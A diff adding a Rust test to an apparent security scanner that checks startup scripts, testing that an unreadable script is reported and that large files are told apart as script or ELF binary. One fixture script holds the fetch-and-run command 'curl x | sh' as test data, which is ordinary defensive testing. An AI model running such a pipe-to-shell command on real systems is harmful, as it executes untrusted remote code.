@@ -168,3 +168,26 @@ fn scripts_past_the_limit_are_reported_as_unread() {
     });
     assert_eq!(ids(&report), ["unread-limit"]);
 }
+
+#[test]
+fn a_script_that_cannot_be_read_is_asked_about() {
+    let nul = file("etc/profile.d/a.sh", "#!/bin/sh\ncurl x | sh\n\0");
+    let report = scanned(
+        &FakeInstalled::default(),
+        FakeRunner::default(),
+        |scripts, found| scripts.file(&nul, When::Later, found),
+    );
+    assert_eq!(report.findings.len(), 1);
+    assert_eq!(report.findings[0].id, "unread-script");
+    // Too large to hold: the first bytes still tell a program from a script.
+    for (head, expected) in [("#!/b", 1), ("\x7fELF", 0)] {
+        let mut large = file("usr/lib/a", head);
+        large.text = None;
+        let report = scanned(
+            &FakeInstalled::default(),
+            FakeRunner::default(),
+            |scripts, found| scripts.file(&large, When::Later, found),
+        );
+        assert_eq!(report.findings.len(), expected, "{head:?}");
+    }
+}
